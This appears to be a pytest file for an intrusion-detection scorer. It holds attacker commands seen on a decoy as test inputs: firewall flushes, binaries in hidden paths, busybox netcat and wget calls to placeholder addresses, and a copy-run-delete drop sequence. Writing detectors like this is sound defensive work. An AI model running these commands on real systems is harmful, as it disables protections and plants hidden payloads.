@@ -1,0 +1,215 @@
+"""What real bots did on a decoy and no rule noticed, with the ordinary commands that
+look most like it."""
+
+import os
+import sys
+
+import pytest
+
+sys.path.insert(0, os.path.dirname(__file__))
+
+from chain_helpers import Host
+from chains import ChainEngine
+from chains.signals import tag_event
+from node_scoring import score_event
+
+
+def verdict(*argv, **event):
+    event = {"comm": argv[0].rsplit("/", 1)[-1][:15], "args": list(argv), **event}
+    return score_event(event)
+
+
+# --- the firewall ----------------------------------------------------------------
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "iptables -F",
+        "/usr/sbin/iptables --flush",
+        "iptables -w -F",
+        "iptables -w 5 -F",
+        "iptables -t filter -F",
+        "ip6tables -F",
+        "iptables-legacy -F",
+        "nft flush ruleset",
+        "nft flush ruleset inet",
+        "busybox iptables -F",
+    ],
+)
+def test_a_firewall_taken_down(command):
+    found = verdict(*command.split())
+    assert found["is_threat"] and "firewall" in found["summary"]
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "iptables -F DOCKER-USER",
+        "iptables -t nat -F",
+        "iptables --table=nat --flush",
+        "iptables -t mangle -F PREROUTING",
+        "iptables --wait -t nat -I OUTPUT -j DOCKER_OUTPUT",
+        "iptables -A INPUT -m comment --comment -F -j ACCEPT",
+        "nft flush table inet sentinel",
+        "nft flush chain inet filter input",
+        "nft list ruleset",
+        "nft -f /etc/nftables.conf",
+    ],
+)
+def test_ordinary_firewall_work(command):
+    assert not verdict(*command.split())["is_threat"]
+
+
+# --- programs that hide ------------------------------------------------------------
+
+
+@pytest.mark.parametrize(
+    "exe",
+    [
+        "/home/.d",
+        "/root/.rrfxd",
+        "/usr/.b",
+        "/dev/.x/bot",
+        "/etc/.cache/run",
+        "/root/.8347768736102555498/sshd",
+        "/home/ann/.../ssh",
+        "/home/ann/. /x",
+    ],
+)
+def test_a_program_in_a_hidden_place(exe):
+    found = verdict(exe, exe=exe)
+    assert found["is_threat"] and "hidden" in found["summary"]
+
+
+@pytest.mark.parametrize("exe", ["/root/sshd", "/srv/www/upload/crond", "/mnt/auditd"])
+def test_a_program_that_borrows_the_name_of_a_service(exe):
+    found = verdict(exe, exe=exe)
+    assert found["is_threat"] and "system service" in found["summary"]
+
+
+def test_the_name_it_was_started_by_counts_too():
+    # The sensor may only have seen the program that this one became.
+    late = {"exe": "/usr/bin/sleep", "cwd": "/home"}
+    assert verdict("./.d", launched="./.d", **late)["is_threat"]
+    assert not verdict("sleep", launched="/usr/bin/sleep", **late)["is_threat"]
+
+
+def test_a_hidden_script_in_a_home_directory_is_ordinary():
+    script = {"exe": "/usr/bin/dash", "comm": ".xsession", "cwd": "/home/ann"}
+    argv = ("/bin/sh", "/home/ann/.xsession")
+    assert not verdict(*argv, launched="/home/ann/.xsession", **script)["is_threat"]
+
+
+def test_a_hidden_script_in_a_system_directory():
+    dash = {"exe": "/usr/bin/dash"}
+    assert verdict("/bin/sh", "/mnt/.run.sh", comm=".run.sh", **dash)["is_threat"]
+    assert verdict("sh", "/usr/.b", **dash)["is_threat"]
+    assert verdict("sh", ".b", cwd="/home", **dash)["is_threat"]
+
+
+@pytest.mark.parametrize(
+    "exe",
+    [
+        "/home/ann/.local/bin/uv",
+        "/home/ann/.cargo/bin/cargo",
+        "/home/ann/.vscode-server/bin/0123456789abcdef/node",
+        "/root/.nvm/versions/node/v22.1.0/bin/node",
+        "/home/ann/app/.venv/bin/python3",
+        "/srv/repo/.git/hooks/pre-commit",
+        "/var/lib/jenkins/.sdkman/candidates/java/21/bin/java",
+        "/opt/app/.runtime/bin/run",
+        "/home/ann/.cache/pre-commit/repo1a2b/bin/ruff",
+        "/nix/store/abc-git/bin/.git-wrapped",
+        "/usr/lib/node_modules/x/node_modules/.bin/tsc",
+        "/usr/local/lib/node_modules/.pnpm/x/esbuild",
+        "/usr/sbin/sshd",
+        "/usr/lib/systemd/systemd",
+        "/snap/core/1/usr/sbin/cron",
+        "/opt/openssh/sbin/sshd",
+        "/init",
+    ],
+)
+def test_ordinary_programs_in_places_with_a_dot(exe):
+    assert not verdict(exe, exe=exe)["is_threat"]
+
+
+@pytest.mark.parametrize(
+    "command",
+    ["bash /home/ann/.bashrc", "sh .husky/pre-commit", "python3 .ci/build.py"],
+)
+def test_ordinary_scripts_with_a_dot(command):
+    argv = command.split()
+    assert not verdict(*argv, exe=f"/usr/bin/{argv[0]}", cwd="/home/ann")["is_threat"]
+
+
+# --- busybox ---------------------------------------------------------------------
+
+
+def test_what_busybox_is_asked_to_be_is_what_counts():
+    assert verdict("/bin/busybox", "chmod", "777", "/tmp/x")["is_threat"]
+    assert verdict("busybox", "nc", "192.0.2.1", "4444")["is_threat"]
+    assert not verdict("busybox", "ls", "/tmp")["is_threat"]
+    assert not verdict("busybox")["is_threat"]
+    assert not verdict("busybox", "--list")["is_threat"]
+    event = {"comm": "busybox", "args": "busybox wget http://192.0.2.9/x".split()}
+    assert [s.technique for s in tag_event(event)] == ["T1105"]
+
+
+def test_a_chain_shows_busybox_as_it_was_run():
+    host = Host(ChainEngine())
+    host.run(100, 50, "bash")
+    host.run(101, 100, "busybox chmod 777 /tmp/x")
+    (chain,) = host.engine.chains()
+    commands = [c["argv"] for n in chain.graph["nodes"] for c in n["commands"]]
+    assert ["busybox", "chmod", "777", "/tmp/x"] in commands
+
+
+# --- received, run, deleted --------------------------------------------------------
+
+
+def drop(host, path, *, remove=None, shell="bash"):
+    """Every command over SSH is a tree of its own, as the server starts them."""
+    exe = path.replace("/bin/", "/usr/bin/", 1) if path.startswith("/bin/") else path
+    host.run(10, 1, "/usr/sbin/sshd -D", uid=0, ses=None)
+    host.run(20, 10, f"scp -t {path}", uid=0)
+    host.run(30, 10, [path], uid=0, exe=exe)
+    host.run(40, 10, ["rm", "-f", remove or path], uid=0)
+
+
+def test_received_run_and_deleted_is_a_chain():
+    host = Host(ChainEngine())
+    drop(host, "/bin/uod53qs2")
+    assert not any(score_event(e)["is_threat"] for _, e in host.events)
+    (chain,) = host.engine.chains()
+    assert chain.origin == "emergent"
+    names = {s.signal.name for s in chain.steps}
+    assert "Program deleted after it ran" in names
+
+
+def test_deleting_another_file_or_only_running_it_is_not():
+    host = Host(ChainEngine())
+    drop(host, "/usr/local/bin/tool", remove="/usr/local/bin/other")
+    assert host.engine.chains() == []
+
+
+def test_a_deploy_script_that_is_copied_run_and_removed_stays_quiet():
+    host = Host(ChainEngine())
+    drop(host, "/home/dev/deploy.sh")
+    assert host.engine.chains() == []
+
+
+def test_a_package_may_remove_what_it_ran():
+    host = Host(ChainEngine())
+    host.run(100, 50, "/usr/bin/dpkg -i x.deb", uid=0)
+    host.run(101, 100, "/usr/bin/helper", uid=0)
+    host.run(102, 100, "rm -f /usr/bin/helper", uid=0)
+    assert not host.engine.graph.suspects
+
+
+def test_remembered_programs_are_bounded(monkeypatch):
+    monkeypatch.setattr("chains.graph._MAX_WRITERS", 50)
+    host = Host(ChainEngine())
+    for i in range(200):
+        host.run(1000 + i, 50, [f"/usr/bin/p{i}"])
+    assert len(host.engine.graph._ran) <= 50
